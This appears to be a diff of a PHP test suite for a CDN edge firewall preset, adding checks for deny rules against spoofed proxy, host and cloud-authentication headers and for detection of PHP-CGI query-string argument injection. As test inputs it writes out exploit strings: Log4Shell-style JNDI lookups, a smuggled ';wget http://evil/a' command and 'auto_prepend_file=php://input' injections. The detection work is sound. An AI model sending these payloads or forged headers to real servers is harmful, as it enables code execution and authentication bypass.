@@ -501,6 +501,38 @@ ext_check('CDN 边缘额外拒绝 X-Original-URI 重写污染头且聚合到已�
 	isset($edgeChains['secpreset_cdn_poison_xoriguri_v1'])
 	&& $edgeChains['secpreset_cdn_poison_xoriguri_v1']['table'] === '!sec_cdn_edge'
 	&& $edgeChains['secpreset_cdn_poison_xoriguri_v1']['models']['acl_header']['header'] === 'X-Original-URI');
+	$round126Cdn = array(
+		'secpreset_cdn_poison_proxy_v1' => 'Proxy',
+		'secpreset_cdn_poison_xhosthdr_v1' => 'X-Host',
+		'secpreset_cdn_poison_xhttphostoverride_v1' => 'X-HTTP-Host-Override',
+		'secpreset_cdn_poison_xorigcookie_v1' => 'X-Original-Cookie',
+		'secpreset_cdn_poison_xfwdcookie_v1' => 'X-Forwarded-Cookie',
+		'secpreset_cdn_poison_xurlscheme_v1' => 'X-Url-Scheme',
+		'secpreset_cdn_poison_xauthreqemail_v1' => 'X-Auth-Request-Email',
+		'secpreset_cdn_poison_xauthreqgroups_v1' => 'X-Auth-Request-Groups',
+		'secpreset_cdn_poison_xfwdgroups_v1' => 'X-Forwarded-Groups',
+		'secpreset_cdn_poison_xfwdroles_v1' => 'X-Forwarded-Roles',
+		'secpreset_cdn_poison_xmsprincipal_v1' => 'X-MS-CLIENT-PRINCIPAL',
+		'secpreset_cdn_poison_xmsprincipalid_v1' => 'X-MS-CLIENT-PRINCIPAL-ID',
+		'secpreset_cdn_poison_xamznoidc_v1' => 'X-Amzn-Oidc-Data',
+		'secpreset_cdn_poison_xamzntoken_v1' => 'X-Amzn-Oidc-Access-Token',
+		'secpreset_cdn_poison_xgoogiap_v1' => 'X-Goog-IAP-JWT-Assertion',
+		'secpreset_cdn_poison_xgoogauthuser_v1' => 'X-Goog-Authenticated-User-Email',
+	);
+	$round126CdnOk = true;
+	foreach ($round126Cdn as $chainName => $headerName) {
+		if (!isset($edgeChains[$chainName])
+			|| $edgeChains[$chainName]['table'] !== '!sec_cdn_edge'
+			|| $edgeChains[$chainName]['arr']['action'] !== 'deny'
+			|| !isset($edgeChains[$chainName]['models']['acl_header'])
+			|| $edgeChains[$chainName]['models']['acl_header']['header'] !== $headerName
+			|| intval($edgeChains[$chainName]['models']['acl_header']['regex']) !== 1
+			|| intval($edgeChains[$chainName]['models']['acl_header']['nc']) !== 1
+			|| $edgeChains[$chainName]['models']['acl_header']['val'] !== '.*') {
+			$round126CdnOk = false;
+		}
+	}
+	ext_check('CDN 边缘新增 HTTPoxy Proxy 与主机/Cookie/云认证伪造头拦截', $round126CdnOk);
 ext_check('CDN 边缘校验 X-Forwarded-Proto 非法协议值并聚合到已有特性',
 	isset($edgeChains['secpreset_cdn_poison_xproto_v1'])
 	&& $edgeChains['secpreset_cdn_poison_xproto_v1']['table'] === '!sec_cdn_edge'
@@ -1179,6 +1211,13 @@ ext_check('CDN 边缘上传拦截 web.config 尾点/ADS 变体',
 		&& preg_match($cdnExploitRe, '${jndi:ldap://evil/a}') === 1
 		&& preg_match($cdnExploitRe, 'php://filter/resource=x') === 1
 		&& preg_match($cdnExploitRe, ';wget http://evil/a') === 1
+		&& preg_match($cdnExploitRe, 'normal-value') === 0);
+	ext_check('CDN 边缘拦截 PHP-CGI 查询串参数注入且不误伤普通参数',
+		$cdnExploitRe !== ''
+		&& preg_match($cdnExploitRe, '?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input') === 1
+		&& preg_match($cdnExploitRe, '%ADd+auto_prepend_file=php://input') === 1
+		&& preg_match($cdnExploitRe, 'auto_append_file=php://input') === 1
+		&& preg_match($cdnExploitRe, 'auto_prepend_file') === 0
 		&& preg_match($cdnExploitRe, 'normal-value') === 0);
 	$cdnExploitName = isset($edgeChains['secpreset_cdn_exploit_name_v1']) ? $edgeChains['secpreset_cdn_exploit_name_v1'] : null;
 	$cdnExploitXff = isset($edgeChains['secpreset_cdn_exploit_xff_v1']) ? $edgeChains['secpreset_cdn_exploit_xff_v1'] : null;
